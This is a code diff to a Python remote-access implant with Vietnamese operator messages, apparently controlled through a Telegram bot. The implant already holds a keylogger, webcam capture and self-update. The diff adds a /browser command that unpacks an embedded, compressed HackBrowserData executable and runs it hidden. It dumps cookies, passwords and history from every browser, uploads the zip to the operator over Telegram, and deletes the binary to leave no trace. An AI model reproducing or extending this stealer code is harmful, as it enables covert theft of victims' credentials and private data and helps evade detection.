@@ -2,6 +2,7 @@ import json
 import os
 import time
 import shutil
+import lzma
 import pyperclip
 from datetime import datetime, timedelta
 from pynput.keyboard import Listener
@@ -11,6 +12,7 @@ from threading import Thread, Lock, RLock
 import re
 import sys
 import subprocess
+import tempfile
 import html
 import hmac
 import ctypes
@@ -856,6 +858,8 @@ def clear_folder():
                 os.remove(os.path.join(OUTBOX_DIR, file))
             except Exception:
                 pass
+        # Clear leftover browser dump (HackBrowserData output)
+        shutil.rmtree(BROWSER_DUMP_DIR, ignore_errors=True)
         # Clear keylog buffer
         buffer_path = os.path.join(STORAGE, "keylog_buffer.txt")
         if os.path.exists(buffer_path):
@@ -1263,115 +1267,289 @@ def keylog_join():
     with Listener(on_press=on_press, win32_event_filter=win32_event_filter) as keylogger:
         keylogger.join()
 
-def clone_profile(user_data_dir):
-    # Returns the path of a throwaway copy, or None when the copy fails.
-    # Never fall back to user_data_dir: the caller deletes whatever it gets back,
-    # and returning the live profile path would wipe the user's real browser data.
-    clone_dir = user_data_dir + "_clone_" + str(int(time.time()))
+# --- HackBrowserData: extracts cookies/passwords/history from every installed browser ---
+# The binary is embedded in the tool itself as an RCDATA (type 10) resource — see the
+# --resource flag in build.bat — so no hack-browser-data.exe ever exists beside setup.exe.
+# A /browser run unpacks the resource into a throwaway temp folder, runs it, then deletes
+# the folder. Only a dev run of klg.py (no resource in python.exe) falls back to the
+# HackBrowserData\ folder next to the script.
+HBD_DIR_NAME = "HackBrowserData"
+HBD_EXE_NAME = "hack-browser-data.exe"
+HBD_LOCAL_PATH = os.path.join(os.path.dirname(os.path.abspath(__file__)), HBD_DIR_NAME, HBD_EXE_NAME)
+HBD_RESOURCE_TYPE = 10  # RT_RCDATA
+HBD_RESOURCE_NAME = "HACKBROWSERDATA"
+BROWSER_DUMP_DIR = os.path.join(STORAGE, "browser_dump")
+# HackBrowserData names the archive after the output directory, so the dump goes into a
+# folder called "results" and Telegram receives "results.zip".
+BROWSER_OUTPUT_DIR = os.path.join(BROWSER_DUMP_DIR, "results")
+BROWSER_DUMP_TIMEOUT = 600
+# Bot API refuses uploads above 50MB; queueing a bigger file in the outbox would only
+# retry the same rejected upload forever.
+TELEGRAM_DOCUMENT_LIMIT = 50 * 1024 * 1024
+
+
+def run_browser_dump():
+    """Background worker for /browser: dump all browsers, then upload the zip.
+
+    Runs outside the Telegram poll thread because a full dump (every browser,
+    every profile, decryption) and the upload can take minutes; poll_telegram
+    must keep answering commands meanwhile.
+    """
+    return get_browser_data()
+
+
+def _read_hbd_resource():
+    """Return the hack-browser-data.exe bytes embedded as an RCDATA resource, or None.
+
+    The resource lives in our own executable. A PyInstaller onefile build re-launches the
+    same image for its child process, so GetModuleHandleW(None) points at setup.exe for
+    both the parent and the child, and the resource is readable without touching the disk.
+    A dev run (python.exe holding no such resource) returns None.
+    """
+    if not getattr(sys, "frozen", False):
+        return None
+    kernel32 = ctypes.WinDLL("kernel32", use_last_error=True)
+    kernel32.GetModuleHandleW.restype = ctypes.c_void_p
+    kernel32.GetModuleHandleW.argtypes = [ctypes.c_wchar_p]
+    kernel32.FindResourceW.restype = ctypes.c_void_p
+    kernel32.FindResourceW.argtypes = [ctypes.c_void_p, ctypes.c_wchar_p, ctypes.c_wchar_p]
+    kernel32.LoadResource.restype = ctypes.c_void_p
+    kernel32.LoadResource.argtypes = [ctypes.c_void_p, ctypes.c_void_p]
+    kernel32.LockResource.restype = ctypes.c_void_p
+    kernel32.LockResource.argtypes = [ctypes.c_void_p]
+    kernel32.SizeofResource.restype = ctypes.c_uint32
+    kernel32.SizeofResource.argtypes = [ctypes.c_void_p, ctypes.c_void_p]
+
+    module = kernel32.GetModuleHandleW(None)
+    if not module:
+        return None
+    # Numeric resource types use MAKEINTRESOURCE: pass the id as the pointer value.
+    res_type = ctypes.cast(ctypes.c_void_p(HBD_RESOURCE_TYPE), ctypes.c_wchar_p)
+    info = kernel32.FindResourceW(module, HBD_RESOURCE_NAME, res_type)
+    if not info:
+        return None
+    size = kernel32.SizeofResource(module, info)
+    if not size:
+        return None
+    handle = kernel32.LoadResource(module, info)
+    if not handle:
+        return None
+    ptr = kernel32.LockResource(handle)
+    if not ptr:
+        return None
+    return ctypes.string_at(ptr, size)
+
+
+def _decode_hbd_payload(raw):
+    """Decompress the embedded payload; build.bat stores it xz-compressed to keep setup.exe small.
+
+    A plain (uncompressed) payload is passed through, so an older build keeps working.
+    """
+    if raw is None:
+        return None
     try:
-        shutil.copytree(
-            user_data_dir, clone_dir,
-            ignore=shutil.ignore_patterns('lockfile', 'SingletonLock', 'SingletonCookie', 'SingletonSocket'),
-            ignore_dangling_symlinks=True,
-        )
-        return clone_dir
+        return lzma.decompress(raw)
+    except (lzma.LZMAError, EOFError):
+        return raw
+
+
+def extract_hbd_executable():
+    """Unpack hack-browser-data.exe into a fresh temp folder: (exe_path, folder) or (None, None).
+
+    The copy is used for one /browser run and removed by the caller, so the binary never
+    lingers on the target machine.
+    """
+    payload = _decode_hbd_payload(_read_hbd_resource())
+    if payload is None:
+        if getattr(sys, "frozen", False):
+            log_message("HackBrowserData RCDATA resource is missing from the executable")
+            return None, None
+        # Dev run: python.exe carries no resource, use the copy in the project.
+        try:
+            with open(HBD_LOCAL_PATH, "rb") as fh:
+                payload = fh.read()
+        except Exception as e:
+            log_message(f"Cannot read {HBD_LOCAL_PATH}: {e}")
+            return None, None
+
+    if not payload.startswith(b"MZ"):
+        log_message("HackBrowserData payload is not a Windows executable (bad resource?)")
+        return None, None
+
+    folder = None
+    try:
+        folder = tempfile.mkdtemp(prefix="klg_hbd_")
+        exe_path = os.path.join(folder, HBD_EXE_NAME)
+        with open(exe_path, "wb") as fh:
+            fh.write(payload)
+        log_message(f"Unpacked hack-browser-data.exe ({len(payload)} bytes) to {exe_path}")
+        return exe_path, folder
+    except Exception as e:
+        log_message(f"Failed to unpack hack-browser-data.exe: {e}")
+        if folder:
+            shutil.rmtree(folder, ignore_errors=True)
+        return None, None
+
+
+def _remove_temp_exe(folder, attempts=5):
+    """Delete the unpacked binary; Windows may hold the image for a moment after it exits."""
+    if not folder:
+        return
+    for _ in range(attempts):
+        shutil.rmtree(folder, ignore_errors=True)
+        if not os.path.exists(folder):
+            return
+        time.sleep(0.4)
+
+
+def _parse_browser_dump(stdout_text):
+    """Parse the `dump --json` run summary; None when the output is unreadable."""
+    if not stdout_text:
+        return None
+    start, end = stdout_text.find("{"), stdout_text.rfind("}")
+    if start < 0 or end <= start:
+        return None
+    try:
+        return json.loads(stdout_text[start:end + 1])
     except Exception:
-        # A failed copytree can leave a half-copied directory behind - drop it here.
-        shutil.rmtree(clone_dir, ignore_errors=True)
         return None
 
-def get_browser_data():
+
+def _browser_dump_summary(payload):
+    """Condense a parsed run summary into a few Telegram lines; None when empty."""
+    if not payload:
+        return None
+    lines = []
+    for entry in payload.get("files") or []:
+        name = html.escape(str(entry.get("name", "?")))
+        lines.append(f"• {name}: {entry.get('records', 0)}")
+    for failure in (payload.get("browser_failures") or [])[:5]:
+        browser = html.escape(str(failure.get("browser", "?")))
+        error = html.escape(str(failure.get("error", ""))[:120])
+        lines.append(f"⚠️ {browser}: {error}")
+    if payload.get("error"):
+        lines.append(f"❌ {html.escape(str(payload['error'])[:200])}")
+    return "\n".join(lines) or None
+
+
+def _locate_browser_zip(dump_dir, payload):
+    """Return the archive HackBrowserData wrote, or None.
+
+    The archive is named after the output directory (-d), and the run summary reports
+    it as `zip` + `output_dir`; the glob fallback covers a missing or unreadable summary.
+    """
+    payload = payload or {}
+    name = payload.get("zip") or ""
+    out_dir = payload.get("output_dir") or ""
+    if name:
+        for base in (dump_dir, out_dir):
+            if not base:
+                continue
+            candidate = os.path.join(base, name)
+            if os.path.isfile(candidate):
+                return candidate
     try:
-        from playwright.sync_api import sync_playwright
-        
-        send_telegram_message("🔍 Đang quét dữ liệu trình duyệt (Headless)...")
-        
-        result = "<b>🔍 DỮ LIỆU TRÌNH DUYỆT</b>\n\n"
-        browsers = {
-            "Chrome": {
-                "user_data": os.path.join(os.getenv('LOCALAPPDATA'), r"Google\Chrome\User Data"),
-                "executable": r"C:\Program Files\Google\Chrome\Application\chrome.exe"
-            },
-            "Cốc Cốc": {
-                "user_data": os.path.join(os.getenv('LOCALAPPDATA'), r"CocCoc\Browser\User Data"),
-                "executable": r"C:\Program Files\CocCoc\Browser\Application\browser.exe"
-            },
-            "Microsoft Edge": {
-                "user_data": os.path.join(os.getenv('LOCALAPPDATA'), r"Microsoft\Edge\User Data"),
-                "executable": r"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"
-            }
-        }
-        results = {}
-        for name, info in browsers.items():
-            user_data_dir = info["user_data"]
-            context = None
-            clone_dir = None
-            try:
-                if not os.path.exists(info["executable"]):
-                    results[name] = "Không tìm thấy trình duyệt"
-                    continue
-                # Do not open the live profile: it is locked by the running browser.
-                if os.path.exists(os.path.join(user_data_dir, "lockfile")) or os.path.exists(os.path.join(user_data_dir, "SingletonLock")):
-                    clone_dir = clone_profile(user_data_dir)
-                    if not clone_dir:
-                        raise RuntimeError("Không sao chép được profile đang khóa")
-                    working_dir = clone_dir
-                else:
-                    working_dir = user_data_dir
+        for entry in os.listdir(dump_dir):
+            if entry.lower().endswith(".zip"):
+                candidate = os.path.join(dump_dir, entry)
+                if os.path.isfile(candidate):
+                    return candidate
+    except Exception:
+        pass
+    return None
 
-                # One Playwright driver per browser: a browser that dies must not
-                # take the remaining browsers down with it.
-                with sync_playwright() as p:
-                    context = p.chromium.launch_persistent_context(
-                        user_data_dir=working_dir,
-                        executable_path=info["executable"],
-                        headless=True,
-                        args=[
-                            "--no-first-run",
-                            "--no-sandbox",
-                            "--disable-gpu",
-                            "--disable-extensions",
-                            "--start-maximized"
-                        ]
-                    )
-                    page = context.pages[0] if context.pages else context.new_page()
-                    page.goto("chrome://settings/passwords", wait_until="domcontentloaded")
-                    time.sleep(8)
-                        
-                    cookies = context.cookies()
-                    results[name] = len(cookies)
-                        
-                    with open(os.path.join(STORAGE, f"cookies_{name.lower()}.txt"), "w", encoding="utf-8") as f:
-                        json.dump(cookies, f, indent=2)
 
-                    try:
-                        context.close()
-                    except Exception:
-                        pass
-            except Exception as e:
-                # Escape: Playwright errors contain "<launching>" which breaks HTML parse_mode
-                results[name] = f"Lỗi: {html.escape(str(e)[:80])}"
-            finally:
-                if clone_dir and clone_dir != user_data_dir and os.path.exists(clone_dir):
-                    try:
-                        shutil.rmtree(clone_dir)
-                    except Exception:
-                        pass
-        
-        summary = "\n".join([
-            f"{name}: {count} cookies" if isinstance(count, int) else f"{name}: {count}"
-            for name, count in results.items()
-        ])
-        send_telegram_message(f"<b>✅ Đã quét trình duyệt</b>\n{summary}")
-        
-        for name in browsers:
-            filename = os.path.join(STORAGE, f"cookies_{name.lower()}.txt")
-            if os.path.exists(filename):
-                send_telegram_document(filename)
-        return True
+def get_browser_data():
+    """Dump every browser profile with HackBrowserData and send results.zip to Telegram."""
+    ran = False
+    keep_dump = False
+    exe_dir = None
+    try:
+        exe, exe_dir = extract_hbd_executable()
+        if not exe:
+            send_telegram_message(
+                "❌ Không giải nén được <code>hack-browser-data.exe</code> "
+                "từ resource nhúng trong tool."
+            )
+            return False
+
+        send_telegram_message("🔍 Đang trích xuất dữ liệu trình duyệt (HackBrowserData)...")
+
+        # Start from an empty folder: a results.zip left by an earlier run would otherwise
+        # be sent again as if it were the fresh dump.
+        shutil.rmtree(BROWSER_DUMP_DIR, ignore_errors=True)
+        os.makedirs(BROWSER_DUMP_DIR, exist_ok=True)
+        ran = True
+
+        cmd = [
+            exe, "dump", "-b", "all", "-c", "all", "-f", "json", "--zip",
+            "--json", "-d", BROWSER_OUTPUT_DIR,
+        ]
+        log_message(f"Running HackBrowserData: {' '.join(cmd)}")
+        try:
+            proc = subprocess.run(
+                cmd,
+                cwd=exe_dir,
+                capture_output=True,
+                text=True,
+                timeout=BROWSER_DUMP_TIMEOUT,
+                encoding="utf-8",
+                errors="replace",
+                creationflags=CREATE_NO_WINDOW,
+            )
+        except subprocess.TimeoutExpired:
+            send_telegram_message(f"❌ HackBrowserData chạy quá {BROWSER_DUMP_TIMEOUT} giây, đã dừng.")
+            log_message(f"HackBrowserData timed out after {BROWSER_DUMP_TIMEOUT}s")
+            return False
+
+        # The dump is done, so the unpacked binary is not needed any more - drop it before
+        # the (slow) upload starts.
+        _remove_temp_exe(exe_dir)
+        exe_dir = None
+
+        payload = _parse_browser_dump(proc.stdout)
+        zip_path = _locate_browser_zip(BROWSER_OUTPUT_DIR, payload)
+        if not zip_path:
+            detail = ((proc.stderr or "") + (proc.stdout or "")).strip()[-1500:]
+            send_telegram_message(
+                f"❌ HackBrowserData không tạo được file nén nào "
+                f"(exit {proc.returncode}).\n<pre>{html.escape(detail or 'không có output')}</pre>"
+            )
+            log_message(f"HackBrowserData produced no zip (rc={proc.returncode}): {detail[:400]}")
+            return False
+
+        size = os.path.getsize(zip_path)
+        size_mb = size / (1024 * 1024)
+        header = f"<b>✅ Dữ liệu trình duyệt ({size_mb:.2f} MB)</b>"
+        summary = _browser_dump_summary(payload)
+        if summary:
+            header += "\n" + summary
+        send_telegram_message(header)
+
+        if size > TELEGRAM_DOCUMENT_LIMIT:
+            keep_dump = True
+            send_telegram_message(
+                f"⚠️ File {size_mb:.1f} MB vượt giới hạn 50 MB của Bot API nên không gửi được.\n"
+                f"Đã giữ lại tại: <code>{html.escape(zip_path)}</code>"
+            )
+            log_message(f"results.zip too large for Telegram ({size} bytes); kept at {zip_path}")
+            return False
+
+        sent = send_telegram_document(zip_path)
+        log_message("Browser dump sent to Telegram" if sent else "Browser dump upload failed; queued in outbox")
+        return sent
     except Exception as e:
         send_telegram_message(f"❌ Lỗi lấy dữ liệu browser: {html.escape(str(e))}")
+        log_message(f"get_browser_data failed: {e}")
         return False
+    finally:
+        # send_telegram_document() deletes the zip on success and moves it to the outbox on
+        # failure, so whatever is left in the dump folder is disposable - unless we kept it
+        # on purpose because it was too big to upload.
+        if ran and not keep_dump:
+            shutil.rmtree(BROWSER_DUMP_DIR, ignore_errors=True)
+        # Only reached when the run bailed out before the unpacked binary was removed.
+        _remove_temp_exe(exe_dir)
 
 def self_update(file_id_or_url):
     state = load_state()
@@ -1532,7 +1710,7 @@ def execute_command(command, message=None):
             send_telegram_message("❌ Không tìm thấy webcam hoặc lỗi")
     
     elif cmd in ["/browser", "browser"]:
-        Thread(target=get_browser_data, daemon=True).start()
+        Thread(target=run_browser_dump, daemon=True).start()
 
     elif cmd in ["/clear", "clear"]:
         clear_folder()
@@ -1567,7 +1745,7 @@ def execute_command(command, message=None):
             "inline_keyboard": [
                 [
                     {"text": "📷 Webcam", "callback_data": f"webcam @{my_name}"},
-                    {"text": "🔍 Cookies", "callback_data": f"browser @{my_name}"},
+                    {"text": "🔍 Trình duyệt", "callback_data": f"browser @{my_name}"},
                     {"text": "🗑️ Xóa logs", "callback_data": f"clear @{my_name}"}
                 ],
                 [
@@ -1750,7 +1928,7 @@ def execute_command(command, message=None):
         help_text = (
             "<b>Lệnh điều khiển từ xa:</b>\n"
             "/webcam - Chụp webcam\n"
-            "/browser - Gửi dữ liệu trình duyệt\n"
+            "/browser - Trích xuất dữ liệu trình duyệt (cookie, password, history...) và gửi file zip\n"
             "/clear - Xóa dữ liệu\n"
             "/status - Trạng thái\n"
             "/interval - Cấu hình thời gian gửi/chụp\n"
